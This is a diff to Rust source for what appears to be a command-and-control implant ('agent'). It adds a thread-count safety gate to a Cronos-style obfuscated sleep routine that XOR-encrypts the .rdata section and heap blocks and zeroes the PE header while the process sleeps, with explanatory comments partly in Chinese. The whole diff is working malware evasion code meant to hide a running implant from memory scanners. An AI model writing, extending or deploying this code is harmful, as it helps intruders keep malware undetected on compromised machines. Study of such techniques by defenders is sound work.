@@ -15,6 +15,9 @@ use windows_sys::Win32::Foundation::{
 use windows_sys::Win32::System::Diagnostics::Debug::{
     IMAGE_FILE_HEADER, IMAGE_NT_HEADERS64, IMAGE_SECTION_HEADER,
 };
+use windows_sys::Win32::System::Diagnostics::ToolHelp::{
+    CreateToolhelp32Snapshot, TH32CS_SNAPTHREAD, THREADENTRY32, Thread32First, Thread32Next,
+};
 use windows_sys::Win32::System::LibraryLoader::GetModuleHandleW;
 use windows_sys::Win32::System::Memory::{
     GetProcessHeap, HeapLock, HeapUnlock, HeapWalk, MEMORY_BASIC_INFORMATION,
@@ -22,8 +25,8 @@ use windows_sys::Win32::System::Memory::{
 };
 use windows_sys::Win32::System::SystemServices::{IMAGE_DOS_HEADER, PROCESS_HEAP_ENTRY_BUSY};
 use windows_sys::Win32::System::Threading::{
-    CreateEventW, CreateTimerQueue, CreateTimerQueueTimer, DeleteTimerQueueEx, SetEvent,
-    WT_EXECUTEINTIMERTHREAD, WT_EXECUTEONLYONCE, WaitForSingleObject,
+    CreateEventW, CreateTimerQueue, CreateTimerQueueTimer, DeleteTimerQueueEx, GetCurrentProcessId,
+    SetEvent, WT_EXECUTEINTIMERTHREAD, WT_EXECUTEONLYONCE, WaitForSingleObject,
 };
 
 /// `MZ` magic bytes — marks a valid DOS stub.
@@ -363,11 +366,54 @@ unsafe fn collect_heap_entries(entries: &mut [HeapEntry; MAX_HEAP_ENTRIES]) -> u
     count
 }
 
+/// 统计当前进程的线程数。
+///
+/// `.rdata` 和堆加密必须在「进程里没有其他线程会读这些内存」时才安全。
+/// 一旦有别的线程在睡眠窗口内执行，它会读到已被 XOR 的字符串、常量或
+/// 分配器元数据，直接触发访问违例。这里用 Toolhelp 快照做一次保守判断：
+/// 只有真正单线程的进程才允许进入完整加密路径。
+///
+/// 快照失败时返回 `u32::MAX`，调用方按「多线程」处理，宁可不加密也不冒险。
+///
+/// # Safety
+///
+/// 只调用 Win32 快照 API，并在返回前关闭快照句柄。
+unsafe fn process_thread_count() -> u32 {
+    let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if snapshot.is_null() || snapshot == INVALID_HANDLE_VALUE {
+        return u32::MAX;
+    }
+
+    let mut entry: THREADENTRY32 = mem::zeroed();
+    entry.dwSize = mem::size_of::<THREADENTRY32>() as u32;
+    let current_process = GetCurrentProcessId();
+    let mut count: u32 = 0;
+
+    if Thread32First(snapshot, &mut entry) != FALSE {
+        loop {
+            if entry.th32OwnerProcessID == current_process {
+                count = count.saturating_add(1);
+            }
+            if Thread32Next(snapshot, &mut entry) == FALSE {
+                break;
+            }
+        }
+    }
+
+    CloseHandle(snapshot);
+    count
+}
+
 /// Perform a Cronos-style obfuscated sleep, optionally with heap encryption.
 ///
 /// When `heap_enc` is `true`, busy heap blocks collected before the timers
 /// start are XOR-encrypted for the duration of the sleep window and
 /// decrypted on wakeup.
+///
+/// `.rdata` and heap encryption are only safe when no other thread can access
+/// those bytes during the sleep window.  The function therefore samples the
+/// process thread count first; multi-threaded processes degrade to PE-header
+/// stomping only, while single-threaded processes get the full treatment.
 ///
 /// Schedules two timer-queue callbacks — one to encrypt at T = 0 and one
 /// to decrypt at T = `duration_ms` — then parks the calling thread on a
@@ -432,16 +478,36 @@ pub fn cronos_sleep(duration_ms: u64, heap_enc: bool) -> Result<(), CronosError>
         let src = std::slice::from_raw_parts(base_ptr, header_backup_len);
         header_backup[..header_backup_len].copy_from_slice(src);
 
-        let (rdata_ptr, rdata_size) = find_rdata_section(base_ptr as *const u8);
+        // ── 线程安全闸门 ─────────────────────────────────────────────
+        // `.rdata` 里放着字符串、常量和运行时的函数指针；堆里放着分配器
+        // 元数据和其他线程正在使用的对象。只要进程里还有别的线程，睡眠
+        // 窗口内它就可能读到已被 XOR 的字节，直接访问违例。这里只在真正
+        // 单线程时做完整加密，否则退化成「只清零 PE 头」，保证 agent 不
+        // 会因为睡眠混淆自己把自己打崩。
+        let thread_count = process_thread_count();
+        let single_threaded = thread_count <= 1;
+        if !single_threaded {
+            tracing::debug!(
+                thread_count,
+                "Cronos sleep: 进程非单线程，跳过 .rdata/堆加密，仅清零 PE 头"
+            );
+        }
+        let effective_heap_enc = heap_enc && single_threaded;
+
+        let (rdata_ptr, rdata_size) = if single_threaded {
+            find_rdata_section(base_ptr as *const u8)
+        } else {
+            (std::ptr::null_mut(), 0)
+        };
 
         // Collect heap entries before creating timers when heap encryption
         // is requested.  All entries are collected here in the main thread
         // and stored in the stack-allocated context so the callbacks do not
         // need to call HeapWalk from the thread-pool context.
         let mut heap_entries = [HeapEntry { ptr: 0, size: 0 }; MAX_HEAP_ENTRIES];
-        let heap_entry_count = if heap_enc { collect_heap_entries(&mut heap_entries) } else { 0 };
-        let heap_key: [u8; 32] = if heap_enc { rand::random() } else { [0u8; 32] };
-
+        let heap_entry_count =
+            if effective_heap_enc { collect_heap_entries(&mut heap_entries) } else { 0 };
+        let heap_key: [u8; 32] = if effective_heap_enc { rand::random() } else { [0u8; 32] };
         let mut ctx = ObfContext {
             base_ptr,
             header_backup,
